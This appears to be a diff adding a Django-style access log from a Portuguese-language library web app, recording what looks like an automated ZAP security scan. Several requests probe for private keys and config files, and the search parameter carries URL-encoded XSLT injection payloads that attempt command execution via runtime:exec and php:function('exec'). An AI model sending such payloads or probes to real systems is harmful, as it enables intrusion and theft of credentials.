+Not Found: /senha/redefinir/enviado/WinSCP.ini
+[mascarado] "GET /senha/redefinir/enviado/WinSCP.ini HTTP/1.1" 404 3889
+Not Found: /senha/redefinir/enviado/.DS_Store
+[mascarado] "GET /senha/redefinir/enviado/.DS_Store HTTP/1.1" 404 3886
+Not Found: /senha/redefinir/enviado/.php_cs.cache
+[mascarado] "GET /senha/redefinir/enviado/.php_cs.cache HTTP/1.1" 404 3898
+Not Found: /senha/redefinir/enviado/DEADJOE
+[mascarado] "GET /senha/redefinir/enviado/DEADJOE HTTP/1.1" 404 3880
+Not Found: /senha/redefinir/enviado/sites/default/private/files/backup_migrate/scheduled/test.txt
+[mascarado] "GET /senha/redefinir/enviado/sites/default/private/files/backup_migrate/scheduled/test.txt HTTP/1.1" 404 4042
+Not Found: /senha/redefinir/enviado/app/etc/local.xml
+[mascarado] "GET /senha/redefinir/enviado/app/etc/local.xml HTTP/1.1" 404 3910
+Not Found: /senha/redefinir/enviado/server.key
+[mascarado] "GET /senha/redefinir/enviado/server.key HTTP/1.1" 404 3889
+Not Found: /senha/redefinir/enviado/privatekey.key
+[mascarado] "GET /senha/redefinir/enviado/privatekey.key HTTP/1.1" 404 3901
+Not Found: /senha/redefinir/enviado/myserver.key
+[mascarado] "GET /senha/redefinir/enviado/myserver.key HTTP/1.1" 404 3895
+Not Found: /senha/redefinir/enviado/key.pem
+[mascarado] "GET /senha/redefinir/enviado/key.pem HTTP/1.1" 404 3880
+Not Found: /senha/redefinir/enviado/id_rsa
+[mascarado] "GET /senha/redefinir/enviado/id_rsa HTTP/1.1" 404 3877
+Not Found: /senha/redefinir/enviado/id_dsa
+[mascarado] "GET /senha/redefinir/enviado/id_dsa HTTP/1.1" 404 3877
+Not Found: /senha/redefinir/enviado/.ssh/id_rsa
+[mascarado] "GET /senha/redefinir/enviado/.ssh/id_rsa HTTP/1.1" 404 3892
+Not Found: /senha/redefinir/enviado/.ssh/id_dsa
+[mascarado] "GET /senha/redefinir/enviado/.ssh/id_dsa HTTP/1.1" 404 3892
+Not Found: /senha/redefinir/enviado/adminer.php
+[mascarado] "GET /senha/redefinir/enviado/adminer.php HTTP/1.1" 404 3892
+Not Found: /senha/redefinir/enviado/vb_test.php
+[mascarado] "GET /senha/redefinir/enviado/vb_test.php HTTP/1.1" 404 3892
+Not Found: /senha/redefinir/enviado/CHANGELOG.txt
+[mascarado] "GET /senha/redefinir/enviado/CHANGELOG.txt HTTP/1.1" 404 3898
+Not Found: /senha/redefinir/enviado/sites/default/files/.ht.sqlite
+[mascarado] "GET /senha/redefinir/enviado/sites/default/files/.ht.sqlite HTTP/1.1" 404 3949
+Not Found: /senha/redefinir/enviado/composer.json
+[mascarado] "GET /senha/redefinir/enviado/composer.json HTTP/1.1" 404 3898
+Not Found: /senha/redefinir/enviado/composer.lock
+[mascarado] "GET /senha/redefinir/enviado/composer.lock HTTP/1.1" 404 3898
+Not Found: /senha/redefinir/enviado/vim_settings.xml
+[mascarado] "GET /senha/redefinir/enviado/vim_settings.xml HTTP/1.1" 404 3907
+Not Found: /senha/redefinir/enviado/server-info
+[mascarado] "GET /senha/redefinir/enviado/server-info HTTP/1.1" 404 3892
+Not Found: /senha/redefinir/enviado/phpinfo.php
+[mascarado] "GET /senha/redefinir/enviado/phpinfo.php HTTP/1.1" 404 3892
+Not Found: /senha/redefinir/enviado/info.php
+[mascarado] "GET /senha/redefinir/enviado/info.php HTTP/1.1" 404 3883
+Not Found: /senha/redefinir/enviado/i.php
+[mascarado] "GET /senha/redefinir/enviado/i.php HTTP/1.1" 404 3874
+Not Found: /senha/redefinir/enviado/test.php
+[mascarado] "GET /senha/redefinir/enviado/test.php HTTP/1.1" 404 3883
+Not Found: /senha/redefinir/enviado/_wpeprivate/config.json
+[mascarado] "GET /senha/redefinir/enviado/_wpeprivate/config.json HTTP/1.1" 404 3928
+Not Found: /senha/redefinir/enviado/_framework/blazor.boot.json
+[mascarado] "GET /senha/redefinir/enviado/_framework/blazor.boot.json HTTP/1.1" 404 3940
+Not Found: /senha/redefinir/enviado/.hg
+[mascarado] "GET /senha/redefinir/enviado/.hg HTTP/1.1" 404 3868
+Not Found: /senha/redefinir/enviado/.bzr
+[mascarado] "GET /senha/redefinir/enviado/.bzr HTTP/1.1" 404 3871
+Not Found: /senha/redefinir/enviado/._darcs
+[mascarado] "GET /senha/redefinir/enviado/._darcs HTTP/1.1" 404 3880
+Not Found: /senha/redefinir/enviado/BitKeeper
+[mascarado] "GET /senha/redefinir/enviado/BitKeeper HTTP/1.1" 404 3886
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /livros/?q=%3C HTTP/1.1" 200 3919
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /livros/?q=%3Cxsl%3Avalue-of+select%3D%22system-property%28%27xsl%3Avendor%27%29%22%2F%3E HTTP/1.1" 200 3995
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=system-property%28%27xsl%3Avendor%27%29%2F%3E HTTP/1.1" 200 3959
+[mascarado] "GET /livros/?q=%22%2F%3E%3Cxsl%3Avalue-of+select%3D%22system-property%28%27xsl%3Avendor%27%29%22%2F%3E%3C%21-- HTTP/1.1" 200 4013
+[mascarado] "GET /livros/?q=%3Cxsl%3Avalue-of+select%3D%22system-property%28%27xsl%3Avendor%27%29%22%2F%3E%3C%21-- HTTP/1.1" 200 4002
+[mascarado] "GET /livros/?q=%3Cxsl%3Avalue-of+select%3D%22document%28%27http%3A%2F%2F127.0.0.1%3A22%27%29%22%2F%3E HTTP/1.1" 200 3997
+[mascarado] "GET /livros/?q=%3Cxsl%3Avariable+name%3D%22rtobject%22+select%3D%22runtime%3AgetRuntime%28%29%22%2F%3E%0A%3Cxsl%3Avariable+name%3D%22process%22+select%3D%22runtime%3Aexec%28%24rtobject%2C%27erroneous_command%27%29%22%2F%3E%0A%3Cxsl%3Avariable+name%3D%22waiting%22+select%3D%22process%3AwaitFor%28%24process%29%22%2F%3E%0A%3Cxsl%3Avalue-of+select%3D%22%24process%22%2F%3E HTTP/1.1" 200 4264
+[mascarado] "GET /livros/?q=%3Cxsl%3Avalue-of+select%3D%22php%3Afunction%28%27exec%27%2C%27erroneous_command+2%3E%26amp%3B1%27%29%22%2F%3E HTTP/1.1" 200 4032
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /cadastro HTTP/1.1" 301 0
+[mascarado] "GET /livros HTTP/1.1" 301 0
+Not Found: /editar/
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+Forbidden: /livros/1/excluir/
+Forbidden: /livros/1/editar/
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+Not Found: /editar/
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+Not Found: /livros/1
+Not Found: /excluir/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/1/excluir HTTP/1.1" 301 0
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+Not Found: /livros/1
+[mascarado] "GET /excluir/ HTTP/1.1" 404 3811
+Not Found: /editar/
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+Not Found: /excluir/
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+Not Found: /livros/1
+[mascarado] "GET /excluir/ HTTP/1.1" 404 3811
+Forbidden: /livros/1/editar/
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+Not Found: /editar/
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+Not Found: /livros/1
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+Not Found: /editar/
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+Forbidden: /livros/1/excluir/
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Not Found: /livros/1
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+Not Found: /excluir/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /excluir/ HTTP/1.1" 404 3811
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+Not Found: /excluir/
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Not Found: /livros/1
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /excluir/ HTTP/1.1" 404 3811
+Not Found: /excluir/
+[mascarado] "GET /livros/1 HTTP/1.1" 404 5605
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /excluir/ HTTP/1.1" 404 3811
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /livros/1/excluir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+Not Found: /editar/
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+Not Found: /editar/
+[mascarado] "GET /cadastro HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+Forbidden: /livros/1/editar/
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET / HTTP/1.1" 302 0
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+Forbidden: /livros/novo/
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos/1/devolver HTTP/1.1" 301 0
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/emprestimos/novo HTTP/1.1" 301 0
+Not Found: /editar/
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/novo HTTP/1.1" 301 0
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /editar/ HTTP/1.1" 404 3808
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /livros/1/excluir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+Forbidden: /livros/emprestimos/1/devolver/
+Not Found: /livros/emprestimos/1
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+Forbidden: /livros/novo/
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/1/excluir/
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/novo HTTP/1.1" 301 0
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+Not Found: /livros/emprestimos/1
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /livros/emprestimos/1/devolver HTTP/1.1" 301 0
+[mascarado] "GET /login HTTP/1.1" 301 0
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+Forbidden: /livros/novo/
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /cadastro HTTP/1.1" 301 0
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET / HTTP/1.1" 302 0
+Forbidden: /livros/emprestimos/novo/
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/emprestimos/novo HTTP/1.1" 301 0
+[mascarado] "GET /livros/1/excluir HTTP/1.1" 301 0
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /livros/novo HTTP/1.1" 301 0
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+Forbidden: /livros/1/excluir/
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /login HTTP/1.1" 301 0
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+Forbidden: /livros/1/editar/
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1/devolver HTTP/1.1" 301 0
+Forbidden: /livros/1/editar/
+Forbidden: /livros/emprestimos/1/devolver/
+Not Found: /senha
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /livros/1/excluir HTTP/1.1" 301 0
+Not Found: /robots.txt
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/emprestimos/novo HTTP/1.1" 301 0
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+Not Found: /robots.txt
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+[mascarado] "GET /livros/novo HTTP/1.1" 301 0
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Not Found: /robots.txt
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /livros/emprestimos/1
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/emprestimos/1 HTTP/1.1" 404 5641
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+Not Found: /robots.txt
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /cadastro HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+Forbidden: /livros/1/editar/
+Forbidden: /livros/novo/
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+Not Found: /robots.txt
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+[mascarado] "GET /livros/emprestimos/novo HTTP/1.1" 301 0
+Not Found: /robots.txt
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/emprestimos/1/devolver HTTP/1.1" 301 0
+Forbidden: /livros/1/editar/
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+Not Found: /robots.txt
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/novo HTTP/1.1" 301 0
+[mascarado] "GET /livros/1/excluir HTTP/1.1" 301 0
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+Forbidden: /livros/novo/
+Not Found: /robots.txt
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+Forbidden: /livros/1/excluir/
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/1/devolver/
+Not Found: /robots.txt
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+Forbidden: /livros/novo/
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+[mascarado] "GET /cadastro/ HTTP/1.1" 302 0
+Not Found: /robots.txt
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+Forbidden: /livros/emprestimos/novo/
+Forbidden: /livros/1/excluir/
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Forbidden: /livros/emprestimos/1/devolver/
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+Forbidden: /livros/1/editar/
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET / HTTP/1.1" 302 0
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /robots.txt
+[mascarado] "GET /livros/emprestimos/1/devolver HTTP/1.1" 301 0
+Forbidden: /livros/1/editar/
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+[mascarado] "GET /livros/1/editar/ HTTP/1.1" 403 43
+[mascarado] "GET /livros/novo HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido/ HTTP/1.1" 200 3411
+Forbidden: /livros/novo/
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+[mascarado] "GET /livros/novo/ HTTP/1.1" 403 43
+Not Found: /robots.txt
+[mascarado] "GET /robots.txt HTTP/1.1" 404 3817
+Forbidden: /livros/1/excluir/
+[mascarado] "GET /livros/emprestimos/ HTTP/1.1" 200 3980
+[mascarado] "GET /livros/emprestimos/novo HTTP/1.1" 301 0
+[mascarado] "GET /livros/1/excluir/ HTTP/1.1" 403 43
+Forbidden: /livros/emprestimos/novo/
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/ HTTP/1.1" 200 3788
+[mascarado] "GET /livros/ HTTP/1.1" 200 4307
+Not Found: /senha
+[mascarado] "GET /livros/emprestimos/novo/ HTTP/1.1" 403 43
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /login/ HTTP/1.1" 200 4015
+[mascarado] "GET /livros/?q=ZAP HTTP/1.1" 200 3918
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /livros/1/editar HTTP/1.1" 301 0
+Forbidden: /livros/emprestimos/1/devolver/
+Forbidden: /livros/emprestimos/1/devolver/
+Not Found: /senha
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /senha/redefinir/enviado/ HTTP/1.1" 200 3583
+[mascarado] "GET /livros/emprestimos/1/devolver/ HTTP/1.1" 403 43
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+Forbidden: /livros/novo/
+Forbidden: /livros/1/editar/
